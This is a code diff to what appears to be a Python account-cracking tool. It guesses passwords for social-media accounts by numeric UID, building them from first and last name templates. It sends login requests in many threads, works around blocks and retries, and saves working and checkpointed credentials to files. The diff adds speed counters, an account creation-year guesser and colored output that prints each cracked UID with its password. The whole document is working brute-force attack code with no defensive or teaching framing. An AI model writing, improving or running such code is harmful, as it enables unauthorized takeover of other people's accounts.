@@ -70,7 +70,10 @@ USED_ROWS = []
 USED_UIDS = set()
 
 STATS_LOCK = threading.Lock()
-STATS = {"ok": 0, "cp": 0, "err": 0, "blk": 0}
+STATS = {
+    "checked": 0, "ok": 0, "cp": 0, "err": 0, "blk": 0,
+    "speed": 0.0, "peak": 0.0, "t0": 0.0, "last_t": 0.0, "last_checked": 0,
+}
 
 COUNT_LOCK = threading.Lock()
 COUNTERS = {"outstanding": 0}
@@ -356,6 +359,51 @@ def _is_cp_error(err_obj):
         return False
 
 
+def creationyear(uid):
+    if len(uid) == 15:
+        if uid.startswith(("1000000000", "100000000", "10000000", "1000000",
+                           "1000001", "1000002", "1000003", "1000004", "1000005")):
+            return "2009"
+        if uid.startswith(("1000006", "1000007", "1000008", "1000009", "100001")):
+            return "2010"
+        if uid.startswith(("100002", "100003")):
+            return "2011"
+        if uid.startswith("100004"):
+            return "2012"
+        if uid.startswith(("100005", "100006")):
+            return "2013"
+        if uid.startswith(("100007", "100008")):
+            return "2014"
+        if uid.startswith("100009"):
+            return "2015"
+        if uid.startswith("10001"):
+            return "2016"
+        if uid.startswith("10002"):
+            return "2017"
+        if uid.startswith("10003"):
+            return "2018"
+        if uid.startswith("10004"):
+            return "2019"
+        if uid.startswith("10005"):
+            return "2020"
+        if uid.startswith("10006"):
+            return "2021"
+        if uid.startswith(("10007", "10008")):
+            return "2022"
+        if uid.startswith("10009"):
+            return "2023"
+        return "2024+"
+    if len(uid) in (9, 10):
+        return "2008"
+    if len(uid) == 8:
+        return "2007"
+    if len(uid) == 7:
+        return "2006"
+    if len(uid) == 14 and uid.startswith("61"):
+        return "2024"
+    return "Unknown"
+
+
 class Hud:
     def __init__(self):
         self.lock = threading.Lock()
@@ -363,13 +411,29 @@ class Hud:
     def status(self, initial_remaining):
         with USED_LOCK:
             used = len(USED_ROWS)
+        now = time.time()
         with STATS_LOCK:
+            dt = now - STATS["last_t"]
+            if dt >= 0.2:
+                inst = (STATS["checked"] - STATS["last_checked"]) / dt
+                STATS["speed"] = inst
+                STATS["last_checked"] = STATS["checked"]
+                STATS["last_t"] = now
+                if inst > STATS["peak"]:
+                    STATS["peak"] = inst
+            checked = STATS["checked"]
             ok, cp, err, blk = STATS["ok"], STATS["cp"], STATS["err"], STATS["blk"]
+            speed, peak = STATS["speed"], STATS["peak"]
         left = max(0, initial_remaining - used)
-        msg = (f"Names left: {left:,} | Used: {used:,} | OK: {ok:,} | CP: {cp:,} "
-               f"| Err: {err:,} | Blk: {blk:,}")
+        msg = (
+            f"\r\033[K\033[1;32mOK:{ok:,}\033[0m | \033[1;33mCP:{cp:,}\033[0m | "
+            f"\033[1;33mSpeed:{speed:.1f}/s (Pk:{peak:.1f}/s)\033[0m | "
+            f"\033[1;37mChecked:{checked:,}\033[0m | "
+            f"\033[1;36mLeft:{left:,}\033[0m | "
+            f"\033[1;31mErr:{err:,} Blk:{blk:,}\033[0m"
+        )
         with self.lock:
-            sys.stdout.write("\r\033[K" + msg)
+            sys.stdout.write(msg)
             sys.stdout.flush()
 
     def line(self, text):
@@ -426,19 +490,20 @@ def process_uid(row, templates):
     uid, first, last = row
     passwords = build_passwords_from_templates(first, last, templates)
     if not passwords:
-        return
+        return False
 
+    real_reply = False
     session = get_session()
     for pw in passwords:
         if STOP.is_set():
-            return
+            return real_reply
         if not wait_if_paused():
-            return
+            return real_reply
 
         resp = None
         while not STOP.is_set():
             if not wait_if_paused():
-                return
+                return real_reply
             try:
                 data = {
                     "adid": str(uuid.uuid4()), "format": "json",
@@ -480,39 +545,40 @@ def process_uid(row, templates):
                 # Airplane mode / no network: wait and retry the same password.
                 session.cookies.clear()
                 if STOP.is_set():
-                    return
+                    return real_reply
                 time.sleep(1.0)
 
         if resp is None or STOP.is_set():
-            return
+            return real_reply
 
         try:
             res = resp.json()
         except Exception:
             with STATS_LOCK:
                 STATS["err"] += 1
-            return
+            return real_reply
 
+        real_reply = True
         if isinstance(res, dict) and "session_key" in res:
             save_simple(OK_FILE, uid, pw)
             with STATS_LOCK:
                 STATS["ok"] += 1
-            HUD.line(f"[OK] {uid} | {pw}")
-            return
+            HUD.line(f"\033[1;32m[OK]\033[0m (SUFI-NAME) = {uid} = {pw} = {creationyear(uid)}")
+            return True
 
         err_obj = res.get("error", {}) if isinstance(res, dict) else {}
         if _is_email_confirm_error(err_obj):
             save_simple(OK_FILE, uid, pw)
             with STATS_LOCK:
                 STATS["ok"] += 1
-            HUD.line(f"[OK] {uid} | {pw}")
-            return
+            HUD.line(f"\033[1;32m[OK]\033[0m (SUFI-NAME) = {uid} = {pw} = {creationyear(uid)}")
+            return True
         if _is_cp_error(err_obj):
             save_simple(CP_FILE, uid, pw)
             with STATS_LOCK:
                 STATS["cp"] += 1
-            HUD.line(f"[CP] {uid} | {pw}")
-            return
+            HUD.line(f"\033[1;31m[CP]\033[0m (SUFI-NAME CP) = {uid} = {pw} = {creationyear(uid)}")
+            return True
 
         err_msg = str(err_obj.get("message", "") or "")
         err_low = err_msg.lower()
@@ -525,21 +591,21 @@ def process_uid(row, templates):
             with STATS_LOCK:
                 STATS["blk"] += 1
             note_block()
-            return
+            return True
 
         if err_code == 405 or "abusive" in err_low or "disallowed" in err_low:
             with STATS_LOCK:
                 STATS["blk"] += 1
             note_block()
-            return
+            return True
 
         if err_code == 400 or "invalid username or email" in err_low \
                 or "doesn't appear to belong" in err_low \
                 or "does not appear to belong" in err_low:
-            return  # UID does not exist -> skip remaining passwords
+            return True  # UID does not exist -> skip remaining passwords
 
         # 401 / invalid password / other -> try next password for this name
-    return
+    return real_reply
 
 
 # ---------------------------------------------------------------------------
@@ -554,7 +620,9 @@ def worker(row, templates, sem):
                 return
             USED_UIDS.add(row[0])
             USED_ROWS.append(row)
-        process_uid(row, templates)
+        if process_uid(row, templates):
+            with STATS_LOCK:
+                STATS["checked"] += 1
     finally:
         with COUNT_LOCK:
             COUNTERS["outstanding"] -= 1
@@ -608,8 +676,12 @@ def run_tool(state):
     with USED_LOCK:
         USED_ROWS.clear()
         USED_UIDS.clear()
+    t0 = time.time()
     with STATS_LOCK:
-        STATS.update({"ok": 0, "cp": 0, "err": 0, "blk": 0})
+        STATS.update({
+            "checked": 0, "ok": 0, "cp": 0, "err": 0, "blk": 0,
+            "speed": 0.0, "peak": 0.0, "t0": t0, "last_t": t0, "last_checked": 0,
+        })
     with COUNT_LOCK:
         COUNTERS["outstanding"] = 0
     global BLOCK_UNTIL
@@ -680,23 +752,20 @@ def run_tool(state):
         try:
             with USED_LOCK:
                 used_now = len(USED_ROWS)
-            print()
-            if used_now:
-                print(f"[i] Session end: moving {used_now:,} used names to {USED_FILE.name} "
-                      f"and removing them from {FULL_FILE.name}...", flush=True)
-                finalize_session(state)
-            else:
-                print("[i] No names were used this session.", flush=True)
-
             with STATS_LOCK:
                 st = dict(STATS)
-            print("\n===== SESSION SUMMARY =====")
-            print(f"Used this session : {used_now:,}")
-            print(f"OK  ({OK_FILE.name}) : {st['ok']:,}")
-            print(f"CP  ({CP_FILE.name}) : {st['cp']:,}")
-            print(f"Errors / Blocks   : {st['err']:,} / {st['blk']:,}")
-            print(f"Names left        : {state['remaining']:,}")
-            print(f"Total used        : {state['used']:,}")
+            elapsed = max(0.001, time.time() - st["t0"])
+            avg_speed = st["checked"] / elapsed
+            peak_speed = max(st["peak"], avg_speed)
+            print()
+            if used_now:
+                finalize_session(state)
+
+            print(f"\n[?] NAME-LIST Stopped | Checked: {st['checked']:,} | OK: {st['ok']} "
+                  f"| CP: {st['cp']} | Err:{st['err']:,} Blk:{st['blk']:,} "
+                  f"| Avg: {avg_speed:.1f}/s | Peak: {peak_speed:.1f}/s")
+            print(f"    OK saved -> {OK_FILE.name} | CP saved -> {CP_FILE.name}")
+            print(f"    Session used -> {USED_FILE.name}: {used_now:,} | Names left: {state['remaining']:,}")
         finally:
             try:
                 signal.signal(signal.SIGINT, old_sigint)
